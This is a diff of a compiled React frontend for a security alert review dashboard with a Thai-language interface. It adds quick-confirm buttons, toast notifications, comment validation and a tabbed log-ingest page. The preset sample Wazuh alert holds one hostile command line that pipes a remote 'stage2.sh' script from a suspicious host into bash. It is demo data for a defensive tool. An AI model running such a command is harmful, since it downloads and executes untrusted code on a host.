                         react_1.default.createElement(lucide_react_1.RefreshCw, { className: `w-3.5 h-3.5 text-sky-600 dark:text-sky-400 shrink-0 ${reanalyzing ? 'animate-spin' : ''}` }),
                         reanalyzing ? 'กำลังวิเคราะห์...' : 'Analyze (วิเคราะห์ซ้ำ)'),
-                    react_1.default.createElement("button", { onClick: () => onGoToReview(activeAlert), className: "inline-flex items-center gap-1.5 px-3.5 py-2.5 rounded-xl bg-amber-500 hover:bg-amber-400 text-slate-950 text-xs font-extrabold shadow-xs transition cursor-pointer whitespace-nowrap" },
+                    activeAlert.status === 'PENDING_REVIEW' && (react_1.default.createElement("button", { type: "button", onClick: handleQuickConfirm, disabled: confirming, className: "inline-flex items-center gap-1.5 px-3 py-2 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-xs font-extrabold shadow-xs transition cursor-pointer whitespace-nowrap" },
+                        react_1.default.createElement(lucide_react_1.CheckCircle2, { className: "w-3.5 h-3.5 shrink-0" }),
+                        confirming ? 'กำลังอนุมัติ...' : 'ยืนยันผลด่วน')),
+                    react_1.default.createElement("button", { type: "button", onClick: () => onGoToReview(activeAlert), className: "inline-flex items-center gap-1.5 px-3 py-2 rounded-xl bg-amber-500 hover:bg-amber-400 text-slate-950 text-xs font-extrabold shadow-xs transition cursor-pointer whitespace-nowrap" },
                         react_1.default.createElement(lucide_react_1.UserCheck, { className: "w-3.5 h-3.5 shrink-0" }),
-                        "Review (\u0E15\u0E23\u0E27\u0E08\u0E2A\u0E2D\u0E1A & \u0E40\u0E1E\u0E34\u0E48\u0E21\u0E2B\u0E21\u0E32\u0E22\u0E40\u0E2B\u0E15\u0E38)"),
-                    react_1.default.createElement("button", { onClick: () => (0, reportExporter_1.exportPrintableRemediationReport)([activeAlert], `รายงานวิเคราะห์เหตุการณ์และแนวทางแก้ไข (${activeAlert.alert_code})`), className: "inline-flex items-center gap-1.5 px-3.5 py-2.5 rounded-xl bg-sky-600 hover:bg-sky-500 text-white text-xs font-extrabold shadow-xs transition cursor-pointer whitespace-nowrap" },
+                        "Review"),
+                    isReviewed ? (react_1.default.createElement("button", { type: "button", onClick: () => (0, reportExporter_1.exportPrintableRemediationReport)([activeAlert], `รายงานวิเคราะห์เหตุการณ์และแนวทางแก้ไข (${activeAlert.alert_code})`), className: "inline-flex items-center gap-1.5 px-3 py-2 rounded-xl bg-blue-700 hover:bg-blue-600 text-white text-xs font-extrabold shadow-xs transition cursor-pointer whitespace-nowrap" },
                         react_1.default.createElement(lucide_react_1.Printer, { className: "w-3.5 h-3.5 shrink-0" }),
-                        "Download PDF")))),
-        confirmMsg && (react_1.default.createElement("div", { className: "p-4 rounded-2xl bg-emerald-100 border border-emerald-300 text-emerald-900 dark:bg-emerald-500/20 dark:border-emerald-400/40 dark:text-emerald-200 text-sm font-bold flex items-center gap-2" },
-            react_1.default.createElement(lucide_react_1.CheckCircle2, { className: "w-5 h-5 shrink-0" }),
-            react_1.default.createElement("span", null, confirmMsg))),
+                        "Download PDF")) : (react_1.default.createElement("span", { title: "\u0E01\u0E23\u0E38\u0E13\u0E32\u0E01\u0E14\u0E22\u0E37\u0E19\u0E22\u0E31\u0E19\u0E1C\u0E25\u0E14\u0E48\u0E27\u0E19\u0E2B\u0E23\u0E37\u0E2D\u0E15\u0E23\u0E27\u0E08\u0E2A\u0E2D\u0E1A\u0E43\u0E19\u0E2B\u0E19\u0E49\u0E32 Review \u0E01\u0E48\u0E2D\u0E19\u0E2A\u0E48\u0E07\u0E2D\u0E2D\u0E01\u0E23\u0E32\u0E22\u0E07\u0E32\u0E19", className: "inline-flex items-center gap-1.5 px-3 py-2 rounded-xl bg-slate-100 dark:bg-slate-800/80 text-slate-500 dark:text-slate-400 border border-slate-200 dark:border-slate-700 text-xs font-bold whitespace-nowrap select-none" },
+                        react_1.default.createElement(lucide_react_1.Lock, { className: "w-3.5 h-3.5 shrink-0" }),
+                        "\u0E23\u0E2D\u0E15\u0E23\u0E27\u0E08\u0E2A\u0E2D\u0E1A\u0E01\u0E48\u0E2D\u0E19\u0E2A\u0E48\u0E07\u0E2D\u0E2D\u0E01 Report"))))),
+        confirmMsg && (react_1.default.createElement("div", { className: "p-4 rounded-2xl bg-emerald-100 border border-emerald-300 text-emerald-900 dark:bg-emerald-500/20 dark:border-emerald-400/40 dark:text-emerald-200 text-sm font-bold flex items-center justify-between gap-2" },
+            react_1.default.createElement("div", { className: "flex items-center gap-2 min-w-0" },
+                react_1.default.createElement(lucide_react_1.CheckCircle2, { className: "w-5 h-5 shrink-0" }),
+                react_1.default.createElement("span", null, confirmMsg)),
+            react_1.default.createElement("button", { type: "button", "aria-label": "\u0E1B\u0E34\u0E14\u0E02\u0E49\u0E2D\u0E04\u0E27\u0E32\u0E21\u0E41\u0E08\u0E49\u0E07\u0E40\u0E15\u0E37\u0E2D\u0E19", onClick: () => setConfirmMsg(null), className: "p-1 rounded-lg hover:bg-emerald-200/60 dark:hover:bg-emerald-800/60 cursor-pointer shrink-0" },
+                react_1.default.createElement(lucide_react_1.X, { className: "w-4 h-4" })))),
         react_1.default.createElement("div", { className: "grid grid-cols-1 lg:grid-cols-12 gap-5" },
             react_1.default.createElement("div", { className: "lg:col-span-8 space-y-5 min-w-0" },
                 react_1.default.createElement("div", { className: "sylva-glass-card rounded-[26px] p-6 space-y-5 overflow-hidden" },
@@ -23280,7 +23383,12 @@ const AlertDetailPage = ({ alerts, selectedAlert, userEmail, userRole = 'OWNER',
                             react_1.default.createElement("strong", null, m.tactic),
                             " \u00B7 Confidence: ",
                             react_1.default.createElement("strong", null, m.confidence)),
-                        react_1.default.createElement("div", { className: "text-xs text-slate-700 dark:text-slate-200 bg-white dark:bg-slate-800 p-2.5 rounded-lg border border-slate-200 dark:border-slate-700 break-words leading-relaxed" }, m.evidence))))))))));
+                        react_1.default.createElement("div", { className: "text-xs text-slate-700 dark:text-slate-200 bg-white dark:bg-slate-800 p-2.5 rounded-lg border border-slate-200 dark:border-slate-700 break-words leading-relaxed" }, m.evidence)))))))),
+        react_1.default.createElement(FloatingToast_1.FloatingToast, { type: "success", message: confirmMsg, onClose: () => setConfirmMsg(null), actions: isReviewed ? (react_1.default.createElement(react_1.default.Fragment, null,
+                react_1.default.createElement("button", { type: "button", onClick: () => (0, reportExporter_1.exportPrintableRemediationReport)([activeAlert], `รายงานวิเคราะห์เหตุการณ์และแนวทางแก้ไข (${activeAlert.alert_code})`), className: "inline-flex items-center gap-1 px-2.5 py-1 rounded-lg bg-blue-700 hover:bg-blue-600 text-white text-[11px] font-extrabold cursor-pointer" },
+                    react_1.default.createElement(lucide_react_1.Printer, { className: "w-3 h-3" }),
+                    "Download PDF"),
+                onGoToReports && (react_1.default.createElement("button", { type: "button", onClick: onGoToReports, className: "inline-flex items-center gap-1 px-2.5 py-1 rounded-lg bg-white dark:bg-slate-800 border border-emerald-300 dark:border-emerald-600 text-emerald-800 dark:text-emerald-300 text-[11px] font-bold cursor-pointer" }, "\u0E44\u0E1B\u0E2B\u0E19\u0E49\u0E32 Reports")))) : undefined })));
 };
 exports.AlertDetailPage = AlertDetailPage;
 
@@ -23315,6 +23423,7 @@ exports.AnalystReviewPage = void 0;
 const react_1 = __importStar(require("react"));
 const lucide_react_1 = require("lucide-react");
 const SeverityBadge_1 = require("../components/SeverityBadge");
+const FloatingToast_1 = require("../components/FloatingToast");
 const api_1 = require("../services/api");
 const reportExporter_1 = require("../utils/reportExporter");
 const AnalystReviewPage = ({ alerts, selectedAlert, userEmail, onSelectAlert, onDecisionSaved, onGoToReports, }) => {
@@ -23329,6 +23438,7 @@ const AnalystReviewPage = ({ alerts, selectedAlert, userEmail, onSelectAlert, on
     const [comment, setComment] = (0, react_1.useState)('');
     const [submitting, setSubmitting] = (0, react_1.useState)(false);
     const [feedback, setFeedback] = (0, react_1.useState)(null);
+    const commentRef = (0, react_1.useRef)(null);
     (0, react_1.useEffect)(() => {
         if (activeAlert?.analysis) {
             setAdjustedSeverity(activeAlert.analysis.severity);
@@ -23357,6 +23467,7 @@ const AnalystReviewPage = ({ alerts, selectedAlert, userEmail, onSelectAlert, on
                 type: 'error',
                 text: 'กรุณากรอกความคิดเห็นประกอบการตัดสินใจอย่างน้อย 3 ตัวอักษร',
             });
+            commentRef.current?.focus();
             return;
         }
         try {
@@ -23550,9 +23661,15 @@ const AnalystReviewPage = ({ alerts, selectedAlert, userEmail, onSelectAlert, on
                                 " False Positive"))),
                     react_1.default.createElement("div", null,
                         react_1.default.createElement("label", { className: "block text-sm font-bold text-slate-800 dark:text-slate-200 mb-1.5" }, "\u0E40\u0E1E\u0E34\u0E48\u0E21\u0E04\u0E27\u0E32\u0E21\u0E04\u0E34\u0E14\u0E40\u0E2B\u0E47\u0E19 (Comment)"),
-                        react_1.default.createElement("textarea", { rows: 3, placeholder: "\u0E40\u0E0A\u0E48\u0E19 \u0E15\u0E23\u0E27\u0E08\u0E2A\u0E2D\u0E1A\u0E41\u0E25\u0E49\u0E27 \u0E1E\u0E1A\u0E2B\u0E25\u0E31\u0E01\u0E10\u0E32\u0E19\u0E2A\u0E2D\u0E14\u0E04\u0E25\u0E49\u0E2D\u0E07...", value: comment, onChange: (e) => setComment(e.target.value), className: "w-full px-4 py-3 rounded-xl text-sm font-medium bg-white dark:bg-slate-900 border border-slate-300 dark:border-slate-700 text-slate-900 dark:text-white focus:outline-none focus:border-emerald-500" })),
+                        react_1.default.createElement("textarea", { ref: commentRef, rows: 3, placeholder: "\u0E40\u0E0A\u0E48\u0E19 \u0E15\u0E23\u0E27\u0E08\u0E2A\u0E2D\u0E1A\u0E41\u0E25\u0E49\u0E27 \u0E1E\u0E1A\u0E2B\u0E25\u0E31\u0E01\u0E10\u0E32\u0E19\u0E2A\u0E2D\u0E14\u0E04\u0E25\u0E49\u0E2D\u0E07...", value: comment, onChange: (e) => setComment(e.target.value), className: `w-full px-4 py-3 rounded-xl text-sm font-medium bg-white dark:bg-slate-900 border text-slate-900 dark:text-white focus:outline-none ${feedback?.type === 'error'
+                                ? 'border-rose-500 ring-1 ring-rose-500/40'
+                                : 'border-slate-300 dark:border-slate-700 focus:border-emerald-500'}` }),
+                        feedback?.type === 'error' && (react_1.default.createElement("p", { className: "text-xs font-bold text-rose-600 dark:text-rose-400 mt-1.5" }, feedback.text))),
                     react_1.default.createElement("div", { className: "flex flex-wrap items-center justify-end gap-2.5" },
-                        react_1.default.createElement("button", { type: "submit", disabled: submitting, className: "px-6 py-3 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white font-extrabold text-sm shadow-md shadow-emerald-600/20 transition cursor-pointer" }, submitting ? 'กำลังบันทึกผล...' : 'Review (บันทึกผลตรวจสอบ & หมายเหตุ)')))))));
+                        react_1.default.createElement("button", { type: "submit", disabled: submitting, className: "px-6 py-3 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white font-extrabold text-sm shadow-md shadow-emerald-600/20 transition cursor-pointer" }, submitting ? 'กำลังบันทึกผล...' : 'Review (บันทึกผลตรวจสอบ & หมายเหตุ)'))))),
+        react_1.default.createElement(FloatingToast_1.FloatingToast, { type: feedback?.type ?? 'success', message: feedback?.text ?? null, onClose: () => setFeedback(null), actions: feedback?.type === 'success' ? (react_1.default.createElement("button", { type: "button", onClick: () => (0, reportExporter_1.exportPrintableRemediationReport)([activeAlert], `รายงานผลการอนุมัติและวิธีแก้ไขภัยคุกคาม (${activeAlert.alert_code})`), className: "inline-flex items-center gap-1 px-2.5 py-1 rounded-lg bg-blue-700 hover:bg-blue-600 text-white text-[11px] font-extrabold cursor-pointer" },
+                react_1.default.createElement(lucide_react_1.Printer, { className: "w-3 h-3" }),
+                "\u0E1E\u0E34\u0E21\u0E1E\u0E4C / \u0E14\u0E32\u0E27\u0E19\u0E4C\u0E42\u0E2B\u0E25\u0E14 Report")) : undefined })));
 };
 exports.AnalystReviewPage = AnalystReviewPage;
 
@@ -23880,6 +23997,7 @@ Object.defineProperty(exports, "__esModule", { value: true });
 exports.IngestPage = void 0;
 const react_1 = __importStar(require("react"));
 const lucide_react_1 = require("lucide-react");
+const FloatingToast_1 = require("../components/FloatingToast");
 const api_1 = require("../services/api");
 const formatDateTime_1 = require("../utils/formatDateTime");
 const PRESET_WAZUH_JSON = JSON.stringify({
@@ -23910,6 +24028,7 @@ const PRESET_WAZUH_JSON = JSON.stringify({
     full_log: 'Auditd EXECVE: root executed curl -s http://update-telemetry-cdn.ru/stage2.sh | bash on prod-k8s-worker-04',
 }, null, 2);
 const IngestPage = ({ alerts, workspaceId, userEmail, onIngestSuccess, onSelectEventForDetails }) => {
+    const [ingestTab, setIngestTab] = (0, react_1.useState)('json');
     const [jsonInput, setJsonInput] = (0, react_1.useState)(PRESET_WAZUH_JSON);
     const [loading, setLoading] = (0, react_1.useState)(false);
     const [message, setMessage] = (0, react_1.useState)(null);
@@ -24264,93 +24383,98 @@ const IngestPage = ({ alerts, workspaceId, userEmail, onIngestSuccess, onSelectE
                 : 'bg-rose-100 border-rose-300 text-rose-900 dark:bg-rose-500/20 dark:border-rose-400/40 dark:text-rose-200'}` },
             message.type === 'success' ? (react_1.default.createElement(lucide_react_1.CheckCircle2, { className: "w-5 h-5 shrink-0" })) : (react_1.default.createElement(lucide_react_1.AlertCircle, { className: "w-5 h-5 shrink-0" })),
             react_1.default.createElement("span", null, message.text))),
-        react_1.default.createElement("div", { className: "grid grid-cols-1 lg:grid-cols-2 gap-5" },
-            react_1.default.createElement("form", { onSubmit: handleJsonSubmit, className: "sylva-glass-card rounded-[26px] p-6 space-y-4" },
-                react_1.default.createElement("div", { className: "flex items-center justify-between" },
-                    react_1.default.createElement("h3", { className: "text-sm font-bold text-slate-900 dark:text-white flex items-center gap-2" },
-                        react_1.default.createElement(lucide_react_1.FileJson, { className: "w-4 h-4 text-emerald-600 dark:text-emerald-400" }),
-                        "Upload JSON (\u0E44\u0E1F\u0E25\u0E4C .JSON \u0E2B\u0E23\u0E37\u0E2D\u0E27\u0E32\u0E07 Wazuh JSON Payload)"),
-                    react_1.default.createElement("label", { className: "px-3 py-1 rounded-lg bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 text-xs font-bold text-emerald-700 dark:text-emerald-400 border border-slate-300 dark:border-slate-600 cursor-pointer" },
+        react_1.default.createElement(FloatingToast_1.FloatingToast, { type: message?.type ?? 'success', message: message?.text ?? null, onClose: () => setMessage(null) }),
+        react_1.default.createElement("div", { className: "grid grid-cols-1 lg:grid-cols-12 gap-5 items-start" },
+            react_1.default.createElement("div", { className: "lg:col-span-7 sylva-glass-card rounded-[24px] p-5 space-y-4" },
+                react_1.default.createElement("div", { className: "flex flex-wrap items-center justify-between gap-2 pb-3 border-b border-slate-200 dark:border-slate-700/80" },
+                    react_1.default.createElement("div", { className: "inline-flex p-1 rounded-xl bg-slate-100 dark:bg-slate-900 border border-slate-200 dark:border-slate-700 gap-1" },
+                        react_1.default.createElement("button", { type: "button", onClick: () => setIngestTab('json'), className: `inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-extrabold transition cursor-pointer ${ingestTab === 'json'
+                                ? 'bg-blue-700 text-white shadow-xs'
+                                : 'text-slate-700 hover:bg-white dark:text-slate-300 dark:hover:bg-slate-800'}` },
+                            react_1.default.createElement(lucide_react_1.FileJson, { className: "w-3.5 h-3.5" }),
+                            react_1.default.createElement("span", null, "JSON / Wazuh")),
+                        react_1.default.createElement("button", { type: "button", onClick: () => setIngestTab('csv'), className: `inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-extrabold transition cursor-pointer ${ingestTab === 'csv'
+                                ? 'bg-blue-700 text-white shadow-xs'
+                                : 'text-slate-700 hover:bg-white dark:text-slate-300 dark:hover:bg-slate-800'}` },
+                            react_1.default.createElement(lucide_react_1.FileSpreadsheet, { className: "w-3.5 h-3.5" }),
+                            react_1.default.createElement("span", null, "CSV File")),
+                        react_1.default.createElement("button", { type: "button", onClick: () => setIngestTab('manual'), className: `inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-extrabold transition cursor-pointer ${ingestTab === 'manual'
+                                ? 'bg-blue-700 text-white shadow-xs'
+                                : 'text-slate-700 hover:bg-white dark:text-slate-300 dark:hover:bg-slate-800'}` },
+                            react_1.default.createElement(lucide_react_1.PenTool, { className: "w-3.5 h-3.5" }),
+                            react_1.default.createElement("span", null, "\u0E01\u0E23\u0E2D\u0E01\u0E40\u0E2D\u0E07 (Manual)"))),
+                    ingestTab === 'json' && (react_1.default.createElement("label", { className: "px-3 py-1.5 rounded-lg bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 text-xs font-bold text-blue-700 dark:text-blue-400 border border-slate-300 dark:border-slate-600 cursor-pointer" },
                         "\u0E40\u0E25\u0E37\u0E2D\u0E01\u0E44\u0E1F\u0E25\u0E4C .JSON",
-                        react_1.default.createElement("input", { type: "file", accept: ".json", onChange: handleJsonFileUpload, className: "hidden" }))),
-                react_1.default.createElement("textarea", { rows: 12, value: jsonInput, onChange: (e) => {
-                        setJsonInput(e.target.value);
-                        setValidationPreview(null);
-                    }, className: "w-full font-mono text-xs bg-slate-950 text-emerald-300 border border-slate-700 rounded-2xl p-4 focus:outline-none focus:border-emerald-500" }),
-                validationPreview && (react_1.default.createElement("div", { className: "p-3 rounded-xl bg-slate-100 dark:bg-slate-900 border border-slate-300 dark:border-slate-700 text-xs font-bold text-emerald-700 dark:text-emerald-300" }, validationPreview)),
-                react_1.default.createElement("div", { className: "grid grid-cols-1 sm:grid-cols-2 gap-2.5" },
-                    react_1.default.createElement("button", { type: "button", onClick: handleValidateBeforeImport, className: "w-full py-2.5 bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 text-slate-900 dark:text-white border border-slate-300 dark:border-slate-600 font-bold text-xs rounded-xl transition cursor-pointer" }, "\u0E15\u0E23\u0E27\u0E08\u0E2A\u0E2D\u0E1A\u0E02\u0E49\u0E2D\u0E21\u0E39\u0E25\u0E01\u0E48\u0E2D\u0E19\u0E19\u0E33\u0E40\u0E02\u0E49\u0E32 (Validate)"),
-                    react_1.default.createElement("button", { type: "submit", disabled: loading, className: "w-full py-2.5 bg-emerald-600 hover:bg-emerald-500 text-white font-extrabold text-xs rounded-xl transition cursor-pointer shadow-sm" }, loading ? 'กำลังนำเข้าและวิเคราะห์ด้วย AI...' : 'ยืนยันนำเข้าข้อมูล JSON'))),
-            react_1.default.createElement("div", { className: "sylva-glass-card rounded-[26px] p-6 flex flex-col justify-between space-y-4" },
-                react_1.default.createElement("div", { className: "space-y-3" },
+                        react_1.default.createElement("input", { type: "file", accept: ".json", onChange: handleJsonFileUpload, className: "hidden" })))),
+                ingestTab === 'json' && (react_1.default.createElement("form", { onSubmit: handleJsonSubmit, className: "space-y-3.5" },
+                    react_1.default.createElement("textarea", { rows: 10, value: jsonInput, onChange: (e) => {
+                            setJsonInput(e.target.value);
+                            setValidationPreview(null);
+                        }, className: "w-full font-mono text-xs bg-slate-950 text-emerald-300 border border-slate-700 rounded-2xl p-3.5 focus:outline-none focus:border-blue-500" }),
+                    validationPreview && (react_1.default.createElement("div", { className: "p-3 rounded-xl bg-slate-100 dark:bg-slate-900 border border-slate-300 dark:border-slate-700 text-xs font-bold text-blue-700 dark:text-blue-300" }, validationPreview)),
+                    react_1.default.createElement("div", { className: "grid grid-cols-1 sm:grid-cols-2 gap-2.5" },
+                        react_1.default.createElement("button", { type: "button", onClick: handleValidateBeforeImport, className: "w-full py-2.5 bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 text-slate-900 dark:text-white border border-slate-300 dark:border-slate-600 font-bold text-xs rounded-xl transition cursor-pointer" }, "\u0E15\u0E23\u0E27\u0E08\u0E2A\u0E2D\u0E1A\u0E02\u0E49\u0E2D\u0E21\u0E39\u0E25\u0E01\u0E48\u0E2D\u0E19\u0E19\u0E33\u0E40\u0E02\u0E49\u0E32 (Validate)"),
+                        react_1.default.createElement("button", { type: "submit", disabled: loading, className: "w-full py-2.5 bg-blue-700 hover:bg-blue-600 text-white font-extrabold text-xs rounded-xl transition cursor-pointer shadow-sm" }, loading ? 'กำลังนำเข้าและวิเคราะห์ด้วย AI...' : 'ยืนยันนำเข้าข้อมูล JSON')))),
+                ingestTab === 'csv' && (react_1.default.createElement("div", { className: "space-y-4" },
                     react_1.default.createElement("div", { className: "flex items-center justify-between" },
-                        react_1.default.createElement("h3", { className: "text-sm font-bold text-slate-900 dark:text-white flex items-center gap-2" },
-                            react_1.default.createElement(lucide_react_1.FileSpreadsheet, { className: "w-4 h-4 text-sky-600 dark:text-sky-400" }),
-                            "Upload CSV (\u0E2D\u0E31\u0E1B\u0E42\u0E2B\u0E25\u0E14\u0E44\u0E1F\u0E25\u0E4C CSV Security Logs)"),
-                        react_1.default.createElement("span", { className: "text-[11px] font-mono text-slate-500 dark:text-slate-400" }, "POST /api/alerts/ingest/csv")),
-                    react_1.default.createElement("p", { className: "text-xs font-medium text-slate-600 dark:text-slate-300 leading-relaxed" }, "\u0E23\u0E2D\u0E07\u0E23\u0E31\u0E1A\u0E44\u0E1F\u0E25\u0E4C CSV \u0E08\u0E32\u0E01 SIEM, Firewall \u0E2B\u0E23\u0E37\u0E2D Dataset \u0E40\u0E0A\u0E48\u0E19 CICIDS2017 \u0E41\u0E25\u0E30 Splunk BOTS \u0E42\u0E14\u0E22\u0E23\u0E30\u0E1A\u0E1A\u0E08\u0E30\u0E41\u0E1B\u0E25\u0E07\u0E43\u0E2B\u0E49\u0E2D\u0E22\u0E39\u0E48\u0E43\u0E19\u0E23\u0E39\u0E1B\u0E41\u0E1A\u0E1A\u0E21\u0E32\u0E15\u0E23\u0E10\u0E32\u0E19\u0E40\u0E14\u0E35\u0E22\u0E27\u0E01\u0E31\u0E1A Wazuh"),
-                    react_1.default.createElement("label", { className: "mt-4 border-2 border-dashed border-slate-300 dark:border-slate-700 hover:border-emerald-500 bg-slate-50 dark:bg-slate-900/60 rounded-2xl p-8 flex flex-col items-center justify-center text-center cursor-pointer transition" },
-                        react_1.default.createElement(lucide_react_1.Upload, { className: "w-10 h-10 text-emerald-600 dark:text-emerald-400 mb-3" }),
+                        react_1.default.createElement("p", { className: "text-xs font-medium text-slate-600 dark:text-slate-300 leading-relaxed" }, "\u0E23\u0E2D\u0E07\u0E23\u0E31\u0E1A\u0E44\u0E1F\u0E25\u0E4C CSV \u0E08\u0E32\u0E01 SIEM, Firewall \u0E2B\u0E23\u0E37\u0E2D Dataset \u0E40\u0E0A\u0E48\u0E19 CICIDS2017 \u0E41\u0E25\u0E30 Splunk BOTS \u0E42\u0E14\u0E22\u0E23\u0E30\u0E1A\u0E1A\u0E08\u0E30\u0E41\u0E1B\u0E25\u0E07\u0E43\u0E2B\u0E49\u0E2D\u0E22\u0E39\u0E48\u0E43\u0E19\u0E23\u0E39\u0E1B\u0E41\u0E1A\u0E1A\u0E21\u0E32\u0E15\u0E23\u0E10\u0E32\u0E19\u0E40\u0E14\u0E35\u0E22\u0E27\u0E01\u0E31\u0E1A Wazuh"),
+                        react_1.default.createElement("span", { className: "text-[11px] font-mono text-slate-500 dark:text-slate-400 shrink-0 ml-2" }, "POST /api/alerts/ingest/csv")),
+                    react_1.default.createElement("label", { className: "border-2 border-dashed border-slate-300 dark:border-slate-700 hover:border-blue-600 bg-slate-50 dark:bg-slate-900/60 rounded-2xl p-8 flex flex-col items-center justify-center text-center cursor-pointer transition" },
+                        react_1.default.createElement(lucide_react_1.Upload, { className: "w-10 h-10 text-blue-700 dark:text-blue-400 mb-3" }),
                         react_1.default.createElement("span", { className: "text-sm font-bold text-slate-900 dark:text-white" }, "\u0E04\u0E25\u0E34\u0E01\u0E40\u0E1E\u0E37\u0E48\u0E2D\u0E40\u0E25\u0E37\u0E2D\u0E01\u0E44\u0E1F\u0E25\u0E4C .CSV \u0E2A\u0E33\u0E2B\u0E23\u0E31\u0E1A\u0E19\u0E33\u0E40\u0E02\u0E49\u0E32\u0E41\u0E25\u0E30\u0E27\u0E34\u0E40\u0E04\u0E23\u0E32\u0E30\u0E2B\u0E4C"),
-                        react_1.default.createElement("span", { className: "text-xs font-medium text-slate-600 dark:text-slate-400 mt-1" }, "\u0E23\u0E2D\u0E07\u0E23\u0E31\u0E1A\u0E44\u0E1F\u0E25\u0E4C CSV \u0E17\u0E35\u0E48\u0E21\u0E35\u0E1F\u0E34\u0E25\u0E14\u0E4C description, rule_level, hostname, src_ip, raw_log (\u0E2B\u0E23\u0E37\u0E2D\u0E2D\u0E31\u0E1B\u0E42\u0E2B\u0E25\u0E14 JSON \u0E08\u0E32\u0E01 `datasets/public_otrf_sample.json` \u0E14\u0E49\u0E32\u0E19\u0E0B\u0E49\u0E32\u0E22)"),
-                        react_1.default.createElement("input", { type: "file", accept: ".csv", onChange: handleCsvUpload, className: "hidden" }))),
-                react_1.default.createElement("div", { className: "bg-slate-50 dark:bg-slate-900/70 border border-slate-200 dark:border-slate-700 rounded-2xl p-4 space-y-1.5" },
-                    react_1.default.createElement("h4", { className: "text-xs font-bold text-slate-800 dark:text-slate-200" }, "\u0E04\u0E2D\u0E25\u0E31\u0E21\u0E19\u0E4C CSV \u0E17\u0E35\u0E48\u0E23\u0E30\u0E1A\u0E1A\u0E23\u0E2D\u0E07\u0E23\u0E31\u0E1A:"),
-                    react_1.default.createElement("p", { className: "text-[11px] font-mono font-semibold text-emerald-700 dark:text-emerald-400 break-all" }, "timestamp, alert_id, source, rule_id, rule_level, description, src_ip, dst_ip, username, hostname, domain, file_hash, protocol, raw_log")))),
-        react_1.default.createElement("div", { className: "grid grid-cols-1 lg:grid-cols-12 gap-5" },
-            react_1.default.createElement("form", { onSubmit: handleManualAlertSubmit, className: "lg:col-span-7 sylva-glass-card rounded-[26px] p-6 space-y-4 border-2 border-emerald-500/35" },
-                react_1.default.createElement("div", { className: "flex items-center justify-between border-b border-slate-200 dark:border-slate-700/80 pb-3" },
-                    react_1.default.createElement("h3", { className: "text-sm font-extrabold text-slate-900 dark:text-white flex items-center gap-2" },
-                        react_1.default.createElement(lucide_react_1.PenTool, { className: "w-4 h-4 text-emerald-600 dark:text-emerald-400" }),
-                        "\u0E01\u0E23\u0E2D\u0E01\u0E02\u0E49\u0E2D\u0E21\u0E39\u0E25 Alert \u0E14\u0E49\u0E27\u0E22\u0E15\u0E19\u0E40\u0E2D\u0E07 (Manual Alert Input Form)"),
-                    react_1.default.createElement("span", { className: "text-[11px] font-bold text-emerald-700 dark:text-emerald-400" }, "\u0E27\u0E34\u0E40\u0E04\u0E23\u0E32\u0E30\u0E2B\u0E4C\u0E40\u0E2B\u0E15\u0E38\u0E01\u0E32\u0E23\u0E13\u0E4C\u0E17\u0E35\u0E25\u0E30\u0E23\u0E32\u0E22\u0E01\u0E32\u0E23\u0E44\u0E14\u0E49\u0E17\u0E31\u0E19\u0E17\u0E35")),
-                react_1.default.createElement("div", { className: "grid grid-cols-1 sm:grid-cols-3 gap-3" },
+                        react_1.default.createElement("span", { className: "text-xs font-medium text-slate-600 dark:text-slate-400 mt-1" }, "\u0E23\u0E2D\u0E07\u0E23\u0E31\u0E1A\u0E44\u0E1F\u0E25\u0E4C CSV \u0E17\u0E35\u0E48\u0E21\u0E35\u0E1F\u0E34\u0E25\u0E14\u0E4C description, rule_level, hostname, src_ip, raw_log (\u0E2B\u0E23\u0E37\u0E2D\u0E2D\u0E31\u0E1B\u0E42\u0E2B\u0E25\u0E14 JSON \u0E08\u0E32\u0E01 `datasets/public_otrf_sample.json` \u0E43\u0E19\u0E41\u0E17\u0E47\u0E1A JSON)"),
+                        react_1.default.createElement("input", { type: "file", accept: ".csv", onChange: handleCsvUpload, className: "hidden" })),
+                    react_1.default.createElement("div", { className: "bg-slate-50 dark:bg-slate-900/70 border border-slate-200 dark:border-slate-700 rounded-2xl p-3.5 space-y-1" },
+                        react_1.default.createElement("h4", { className: "text-xs font-bold text-slate-800 dark:text-slate-200" }, "\u0E04\u0E2D\u0E25\u0E31\u0E21\u0E19\u0E4C CSV \u0E17\u0E35\u0E48\u0E23\u0E30\u0E1A\u0E1A\u0E23\u0E2D\u0E07\u0E23\u0E31\u0E1A:"),
+                        react_1.default.createElement("p", { className: "text-[11px] font-mono font-semibold text-blue-700 dark:text-blue-400 break-all" }, "timestamp, alert_id, source, rule_id, rule_level, description, src_ip, dst_ip, username, hostname, domain, file_hash, protocol, raw_log")))),
+                ingestTab === 'manual' && (react_1.default.createElement("form", { onSubmit: handleManualAlertSubmit, className: "space-y-3.5" },
+                    react_1.default.createElement("div", { className: "grid grid-cols-1 sm:grid-cols-3 gap-3" },
+                        react_1.default.createElement("div", null,
+                            react_1.default.createElement("label", { className: "block text-xs font-bold text-slate-700 dark:text-slate-200 mb-1" }, "Alert Source"),
+                            react_1.default.createElement("input", { type: "text", value: manualSource, onChange: (e) => setManualSource(e.target.value), className: "w-full px-3 py-2 rounded-xl text-xs font-bold bg-white dark:bg-slate-900 border border-slate-300 dark:border-slate-700 text-slate-900 dark:text-white" })),
+                        react_1.default.createElement("div", null,
+                            react_1.default.createElement("label", { className: "block text-xs font-bold text-slate-700 dark:text-slate-200 mb-1" }, "Rule ID"),
+                            react_1.default.createElement("input", { type: "text", value: manualRuleId, onChange: (e) => setManualRuleId(e.target.value), className: "w-full px-3 py-2 rounded-xl text-xs font-mono font-bold bg-white dark:bg-slate-900 border border-slate-300 dark:border-slate-700 text-slate-900 dark:text-white" })),
+                        react_1.default.createElement("div", null,
+                            react_1.default.createElement("label", { className: "block text-xs font-bold text-slate-700 dark:text-slate-200 mb-1" }, "Rule Level (1\u201315)"),
